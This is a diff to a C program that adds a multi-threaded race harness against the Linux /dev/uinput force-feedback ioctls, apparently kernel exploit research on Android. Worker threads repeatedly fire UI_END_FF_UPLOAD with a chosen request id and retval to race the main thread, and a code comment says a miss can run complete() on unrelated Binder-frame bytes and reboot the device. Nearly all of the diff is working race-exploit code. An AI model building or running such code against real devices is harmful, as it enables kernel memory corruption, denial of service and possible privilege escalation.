@@ -41,6 +41,22 @@ struct begin_racer {
 	int index;
 };
 
+struct end_race {
+	int fd;
+	int retval;
+	atomic_int active_id;
+	atomic_bool running;
+	atomic_bool stop;
+	atomic_ulong successes;
+	atomic_ulong invalids;
+	atomic_ulong other_errors;
+};
+
+struct end_racer {
+	struct end_race *race;
+	int index;
+};
+
 static void *ff_worker(void *opaque)
 {
 	struct worker *worker = opaque;
@@ -139,6 +155,120 @@ static void *begin_race_worker(void *opaque)
 		}
 	}
 	return NULL;
+}
+
+static void *end_race_worker(void *opaque)
+{
+	struct end_racer *racer = opaque;
+	struct end_race *race = racer->race;
+	char name[16];
+
+	snprintf(name, sizeof(name), "av_end_r%d", racer->index);
+	pthread_setname_np(pthread_self(), name);
+	while (!atomic_load_explicit(&race->stop, memory_order_acquire)) {
+		struct uinput_ff_upload upload;
+		int id;
+
+		if (!atomic_load_explicit(&race->running, memory_order_acquire)) {
+			sched_yield();
+			continue;
+		}
+		id = atomic_load_explicit(&race->active_id, memory_order_relaxed);
+		if (id < 0 || id >= QUALIFIER_MAX_REQUEST_ID)
+			continue;
+		memset(&upload, 0, sizeof(upload));
+		upload.request_id = (unsigned int)id;
+		upload.retval = race->retval;
+		if (ioctl(race->fd, UI_END_FF_UPLOAD, &upload) == 0)
+			atomic_fetch_add_explicit(&race->successes, 1, memory_order_relaxed);
+		else if (errno == EINVAL)
+			atomic_fetch_add_explicit(&race->invalids, 1, memory_order_relaxed);
+		else
+			atomic_fetch_add_explicit(&race->other_errors, 1, memory_order_relaxed);
+	}
+	return NULL;
+}
+
+/*
+ * Rooted-reference experiment only. A synchronization miss can execute
+ * complete() on unrelated Binder-frame bytes and reboot the device. The
+ * 2026-12-19 v4 synchronizer timed out/offlined Oracle; do not run this mode
+ * again until prior-boot evidence is bound and timeout becomes fail-contained.
+ */
+static int run_service_end_sync(int fd, const char *sysname, int target_uploads,
+		int thread_count, int retval)
+{
+	struct end_race race;
+	struct end_racer racers[64];
+	pthread_t threads[64];
+	struct uinput_ff_upload answer;
+	struct timespec admission = { .tv_nsec = 1000000 };
+	struct timespec drain = { .tv_nsec = 10000000 };
+	int created = 0, uploads = 0, error = 0;
+
+	memset(&race, 0, sizeof(race));
+	race.fd = fd;
+	race.retval = retval;
+	atomic_init(&race.active_id, -1);
+	atomic_init(&race.running, false);
+	atomic_init(&race.stop, false);
+	atomic_init(&race.successes, 0);
+	atomic_init(&race.invalids, 0);
+	atomic_init(&race.other_errors, 0);
+	for (created = 0; created < thread_count; created++) {
+		racers[created].race = &race;
+		racers[created].index = created;
+		if (pthread_create(&threads[created], NULL, end_race_worker,
+				&racers[created]) != 0) {
+			error = -errno;
+			break;
+		}
+	}
+	if (error)
+		goto stop;
+	pthread_setname_np(pthread_self(), "av_end_rmain");
+	printf("READY_UINPUT_FF_END_SYNC name=Codex_uinput_FF_normal_qualifier "
+		"sysname=%s target_uploads=%d threads=%d retval=0x%08x\n", sysname,
+		target_uploads, thread_count, (unsigned int)retval);
+	fflush(stdout);
+	while (uploads < target_uploads) {
+		unsigned int id;
+
+		error = wait_request(fd, UI_FF_UPLOAD, &id, 30000);
+		if (error)
+			break;
+		memset(&answer, 0, sizeof(answer));
+		answer.request_id = id;
+		if (ioctl(fd, UI_BEGIN_FF_UPLOAD, &answer) < 0) {
+			error = -errno;
+			break;
+		}
+		if (answer.effect.type != FF_RUMBLE) {
+			error = -EPROTO;
+			break;
+		}
+		atomic_store_explicit(&race.active_id, (int)id, memory_order_relaxed);
+		atomic_store_explicit(&race.running, true, memory_order_release);
+		nanosleep(&admission, NULL);
+		answer.retval = retval;
+		if (ioctl(fd, UI_END_FF_UPLOAD, &answer) < 0 && errno != EINVAL) {
+			error = -errno;
+			break;
+		}
+		uploads++;
+	}
+	nanosleep(&drain, NULL);
+
+stop:
+	atomic_store_explicit(&race.running, false, memory_order_release);
+	atomic_store_explicit(&race.stop, true, memory_order_release);
+	for (int index = 0; index < created; index++)
+		pthread_join(threads[index], NULL);
+	printf("RESULT_UINPUT_FF_END_SYNC uploads=%d successes=%lu invalids=%lu "
+		"other_errors=%lu retval=0x%08x\n", uploads, atomic_load(&race.successes),
+		atomic_load(&race.invalids), atomic_load(&race.other_errors),
+		(unsigned int)retval);
+	return error;
 }
 
 static void print_effect_qwords(const char *name, const struct ff_effect *effect)
@@ -410,8 +540,13 @@ int main(int argc, char **argv)
 	bool begin_race = argc == 4 && strcmp(argv[1], "--service-begin-race") == 0;
 	bool rapid_begin_race = argc == 4 &&
 		strcmp(argv[1], "--service-begin-race-rapid") == 0;
+	bool end_sync = argc == 4 && strcmp(argv[1], "--service-end-sync") == 0;
+	bool rapid_end_sync = argc == 5 &&
+		strcmp(argv[1], "--service-end-sync-rapid") == 0;
 	int trace_uploads = 0;
 	int race_threads = 0;
+	int end_retval = 0;
+	int end_uploads = 1;
 
 	if (service_trace) {
 		char *end = NULL;
@@ -436,6 +571,37 @@ int main(int argc, char **argv)
 		}
 		trace_uploads = (int)parsed_uploads;
 		race_threads = (int)parsed_threads;
+	}
+	if (end_sync) {
+		char *thread_end = NULL, *retval_end = NULL;
+		long parsed_threads = strtol(argv[2], &thread_end, 10);
+		unsigned long parsed_retval = strtoul(argv[3], &retval_end, 0);
+
+		if (!thread_end || *thread_end || parsed_threads < 2 || parsed_threads > 64 ||
+				!retval_end || *retval_end || parsed_retval > 0xffffffffUL) {
+			fprintf(stderr, "INVALID_END_SYNC threads=%s retval=%s\n",
+				argv[2], argv[3]);
+			return 2;
+		}
+		race_threads = (int)parsed_threads;
+		end_retval = (int)(unsigned int)parsed_retval;
+	}
+	if (rapid_end_sync) {
+		char *upload_end = NULL, *thread_end = NULL, *retval_end = NULL;
+		long parsed_uploads = strtol(argv[2], &upload_end, 10);
+		long parsed_threads = strtol(argv[3], &thread_end, 10);
+		unsigned long parsed_retval = strtoul(argv[4], &retval_end, 0);
+
+		if (!upload_end || *upload_end || parsed_uploads < 1 || parsed_uploads > 100000 ||
+				!thread_end || *thread_end || parsed_threads < 2 || parsed_threads > 64 ||
+				!retval_end || *retval_end || parsed_retval > 0xffffffffUL) {
+			fprintf(stderr, "INVALID_RAPID_END_SYNC uploads=%s threads=%s retval=%s\n",
+				argv[2], argv[3], argv[4]);
+			return 2;
+		}
+		end_uploads = (int)parsed_uploads;
+		race_threads = (int)parsed_threads;
+		end_retval = (int)(unsigned int)parsed_retval;
 	}
 
 	ufd = open("/dev/uinput", O_RDWR | O_NONBLOCK | O_CLOEXEC);
@@ -485,6 +651,15 @@ int main(int argc, char **argv)
 			rapid_begin_race);
 		if (error)
 			fprintf(stderr, "SERVICE_BEGIN_RACE_TERMINAL result=%d\n", error);
+		else
+			result = 0;
+		goto cleanup;
+	}
+	if (end_sync || rapid_end_sync) {
+		error = run_service_end_sync(ufd, sysname, end_uploads, race_threads,
+			end_retval);
+		if (error)
+			fprintf(stderr, "SERVICE_END_SYNC_TERMINAL result=%d\n", error);
 		else
 			result = 0;
 		goto cleanup;
